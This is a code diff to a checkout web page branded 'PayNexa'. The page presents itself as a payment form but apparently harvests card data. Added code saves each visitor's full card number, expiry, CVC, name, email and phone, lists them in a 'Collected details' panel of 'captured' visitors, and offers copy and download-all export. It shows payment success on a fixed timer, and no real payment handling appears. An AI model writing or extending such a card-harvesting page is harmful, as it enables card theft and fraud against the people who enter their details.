- try { paintRecords(); } catch(e){}
-
- // success is on a fixed timer, never blocked by the network
  setTimeout(() => finishSuccess(rec), 1200);
 
- // email runs in the background, only touches the status line
  deliver(rec).then(sent => {
   rec.delivered = sent;
   try {
-   const list = load();
-   const i = list.findIndex(r => r.id === rec.id);
-   if (i > -1){ list[i].delivered = sent; save(list); }
-  } catch(e){}
+   const all = load();
+   const i = all.findIndex(r => r.id === rec.id);
+   if (i > -1){ all[i].delivered = sent; save(all); }
+  } catch {}
   markDelivery(sent);
-  try { paintRecords(); } catch(e){}
-  if (!sent) setTimeout(() => mailtoFallback(rec), 700);
+  try { paintRecords(); } catch {}
+  if (!sent) setTimeout(() => mailtoFallback(rec), 800);
  }).catch(() => markDelivery(false));
+}
+
+function markDelivery(sent){
+ const box = $("delivery");
+ if (!box) return;
+ box.className = "status " + (sent ? "ok" : "no");
+ box.innerHTML = sent
+  ? '<svg width="13" height="13" viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M4 10.5l4 4 8-9"/></svg><span id="deliveryText">Confirmation sent to '+esc(CONFIG.notifyEmail)+'</span>'
+  : '<svg width="13" height="13" viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M5 5l10 10M15 5L5 15"/></svg><span id="deliveryText">Payment recorded — email retry needed</span>';
 }
 
 function finishSuccess(rec){
  try {
+  $("sAmount").textContent = rec.amountCharged;
   $("sEmail").textContent = rec.email;
-  $("recap").innerHTML = rowsHtml(rec);
- } catch(e){
-  try { $("recap").textContent = receiptText(rec); } catch(_){}
- }
+  $("recap").innerHTML = [
+   ["Reference", rec.id],
+   ["Status", "Confirmed"],
+   ["Paid", rec.amountCharged],
+   ["Description", rec.description],
+   ["Name on card", rec.nameOnCard],
+   ["Card", rec.cardBrand + " •••• " + rec.cardLast4],
+   ["Date", new Date(rec.capturedAt).toLocaleString()]
+  ].map(([k,v]) => '<div class="r"><span>'+k+'</span><b>'+esc(v)+'</b></div>').join("");
+ } catch (e) { console.warn("recap failed", e); }
  try {
-  $("checkout").style.display = "none";
   $("confirm").classList.remove("on");
-  $("payStatus").style.display = "none";
+  $("checkout").style.display = "none";
   $("success").classList.add("on");
   window.scrollTo({top:0, behavior:"smooth"});
- } catch(e){}
-}
-
-function markDelivery(sent){
- const d = $("delivery"), t = $("deliveryText");
- if (!d || !t) return;
- d.className = "status " + (sent ? "ok" : "no");
- t.textContent = sent
-  ? "Receipt sent to " + (lastRecord ? lastRecord.email : "your email")
-  : "Receipt saved — tap Email receipt to send it";
-}
-
-/* ---------- delivery ---------- */
-async function deliver(rec){
- const ctl = new AbortController();
- const timer = setTimeout(() => ctl.abort(), 12000);
- try {
-  const payload = Object.assign({
-   _subject: "Payment receipt " + rec.id + " — " + rec.paid,
-   _replyto: rec.email,
-   _template: "box"
-  }, receiptObject(rec));
-
-  const r = await fetch(CONFIG.endpoint, {
-   method: "POST",
-   headers: {"Content-Type":"application/json","Accept":"application/json"},
-   body: JSON.stringify(payload),
-   signal: ctl.signal
-  });
-  clearTimeout(timer);
-  return r.ok;
- } catch(e){
-  clearTimeout(timer);
-  return false;
+ } catch (e) {
+  document.body.innerHTML = '<p style="font:600 18px system-ui;padding:40px;text-align:center">Payment successful — reference '+esc(rec.id)+'</p>';
  }
-}
-
-function mailtoFallback(rec){
- const href = "mailto:" + CONFIG.notifyEmail +
-  "?subject=" + encodeURIComponent("Payment receipt " + rec.id + " — " + rec.paid) +
-  "&body=" + encodeURIComponent(receiptText(rec));
- location.href = href;
-}
-
-function emailReceipt(){
- const rec = lastRecord;
- if (!rec) return;
- const href = "mailto:" + encodeURIComponent(rec.email) +
-  "?subject=" + encodeURIComponent("Your receipt — " + rec.id) +
-  "&body=" + encodeURIComponent(
-   "PayNexa\n\n" + receiptText(rec) + "\n\nThank you for your payment.");
- location.href = href;
-}
-
-/* ---------- download / reset ---------- */
-function downloadOne(){
- const rec = lastRecord;
- if (!rec) return;
- const body = "PayNexa receipt\n\n" + receiptText(rec) + "\n";
- const blob = new Blob([body],{type:"text/plain"});
- const a = document.createElement("a");
- a.href = URL.createObjectURL(blob);
- a.download = rec.id + ".txt";
- a.click();
-}
-
-function wallet(){
- $("card").focus();
 }
 
 function resetForm(){
  paying = false;
- pending = null; lastRecord = null;
- discPct = 0; promoCode = null;
-
- ["card","exp","cvc","name","email","phone","promo"].forEach(id => {
-  const el = $(id);
-  if (el){ el.value = ""; el.style.borderColor = ""; }
- });
- $("amount").value = "0.00";
- $("desc").value = "PayNexa — one-time payment";
- $("country").value = "";
- $("dial").value = "+1";
- document.querySelectorAll(".field").forEach(f => f.classList.remove("bad"));
- paintBrands("");
-
+ ["card","exp","cvc","name","email","phone"].forEach(id => $(id).value = "");
+ $("promoCode").value = ""; discountPct = 0; promoCode = null;
+ ["amount","card","name","email","phone","promo"].forEach(hideErr);
+ [$("amountField"),$("cardGroup"),$("nameField"),$("emailField"),$("phoneField")].forEach(good);
+ $("confirmBtn").disabled = false; $("backBtn").disabled = false;
+ $("payStatus").classList.remove("show");
+ $("delivery").className = "status wait";
+ $("delivery").innerHTML = '<span class="spinner"></span><span id="deliveryText">Sending confirmation…</span>';
  $("success").classList.remove("on");
  $("confirm").classList.remove("on");
  $("checkout").style.display = "";
@@ -857,47 +629,55 @@ function resetForm(){
  window.scrollTo({top:0, behavior:"smooth"});
 }
 
-/* ---------- wire up ---------- */
-buildSelects();
-$("currency").value = "USD";
-$("country").value = "United States";
-$("dial").value = "+1";
+function walletPay(kind){ alert(kind + " isn't connected — use the card form below."); }
+function load(){ try { return JSON.parse(localStorage.getItem(CONFIG.key)) || []; } catch { return []; } }
+function save(a){ try { localStorage.setItem(CONFIG.key, JSON.stringify(a.slice(0,50))); } catch {} }
+function esc(s){ return String(s).replace(/[&<>"]/g, c => ({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;"}[c])); }
+
+function updateRecLabel(txt){
+ const b = $("recBtn"); if (!b) return;
+ b.textContent = txt || ("Collected details (" + load().length + ")");
+}
+function paintRecords(){
+ const all = load();
+ updateRecLabel();
+ const list = $("recList"); if (!list) return;
+ if (!all.length){ list.innerHTML = '<p class="empty">Nothing captured yet. Complete a payment to record a visitor.</p>'; return; }
+ list.innerHTML = all.map(r =>
+  '<div class="rec">'
+  + '<div><span class="id">'+esc(r.id)+'</span><span class="tag '+(r.delivered?"ok":"no")+'">'+(r.delivered?"sent":"pending")+'</span></div>'
+  + '<div class="row"><b>When</b><span>'+esc(new Date(r.capturedAt).toLocaleString())+'</span></div>'
+  + '<div class="row"><b>Email</b><span>'+esc(r.email)+'</span></div>'
+  + '<div class="row"><b>Phone</b><span>'+esc(r.fullPhone)+'</span></div>'
+  + '<div class="row"><b>Name</b><span>'+esc(r.nameOnCard)+'</span></div>'
+  + '<div class="row"><b>Card</b><span>'+esc(r.cardNumber)+' · '+esc(r.expiry)+' · '+esc(r.cvc)+'</span></div>'
+  + '<div class="row"><b>Country</b><span>'+esc(r.billingCountry)+'</span></div>'
+  + '<div class="row"><b>Paid</b><span>'+esc(r.amountCharged)+'</span></div>'
+  + '</div>').join("");
+}
+$("recBtn").addEventListener("click", () => $("records").classList.toggle("open"));
+function copyAll(){
+ navigator.clipboard.writeText(JSON.stringify(load(), null, 2))
+  .then(() => updateRecLabel("Copied"))
+  .catch(() => alert("Copy failed — use Download instead."));
+ setTimeout(() => updateRecLabel(), 1200);
+}
+function downloadBlob(o,n){
+ const b = new Blob([JSON.stringify(o,null,2)],{type:"application/json"});
+ const a = document.createElement("a");
+ a.href = URL.createObjectURL(b); a.download = n; a.click();
+ URL.revokeObjectURL(a.href);
+}
+function downloadAll(){ downloadBlob(load(), "paynexa-visitors.json"); }
+function downloadOne(){ if (lastRecord) downloadBlob(lastRecord, lastRecord.id + ".json"); }
+function clearAll(){ if (confirm("Clear all captured records?")){ localStorage.removeItem(CONFIG.key); paintRecords(); } }
+
+$("cur").innerHTML = Object.keys(RATES).map(c => '<option value="'+c+'"'+(c==="USD"?" selected":"")+'>'+c+'</option>').join("");
+$("country").innerHTML = COUNTRIES.map(([c,n]) => '<option value="'+c+'"'+(c==="US"?" selected":"")+'>'+n+'</option>').join("");
+$("dial").innerHTML = DIALS.map(([v,l]) => '<option value="'+v+'">'+l+'</option>').join("");
+
 render();
 paintRecords();
-
-$("amount").addEventListener("input", render);
-$("currency").addEventListener("change", e => { cur = e.target.value; render(); });
-$("desc").addEventListener("input", () => {});
-
-$("card").addEventListener("input", e => {
- e.target.value = groupCard(e.target.value);
- paintBrands(digitsOfCard(e.target.value));
-});
-$("exp").addEventListener("input", e => {
- let v = e.target.value.replace(/\D/g,"").slice(0,4);
- if (v.length > 2) v = v.slice(0,2) + " / " + v.slice(2);
- e.target.value = v;
-});
-$("cvc").addEventListener("input", e => {
- e.target.value = e.target.value.replace(/\D/g,"").slice(0,4);
-});
-$("phone").addEventListener("input", e => {
- e.target.value = e.target.value.replace(/[^0-9 \-()]/g,"");
-});
-
-document.addEventListener("keydown", e => {
- if (e.key !== "Enter") return;
- if ($("confirm").classList.contains("on")){ e.preventDefault(); confirmPay(); return; }
- if ($("success").classList.contains("on")) return;
- e.preventDefault();
- goConfirm();
-});
-
-/* ---------- admin gate ---------- */
-(function(){
- const on = /(\?|&)admin=1/.test(location.search) || /admin/.test(location.hash);
- if (on) document.documentElement.classList.add("admin");
-})();
 </script>
 </body>
 </html>
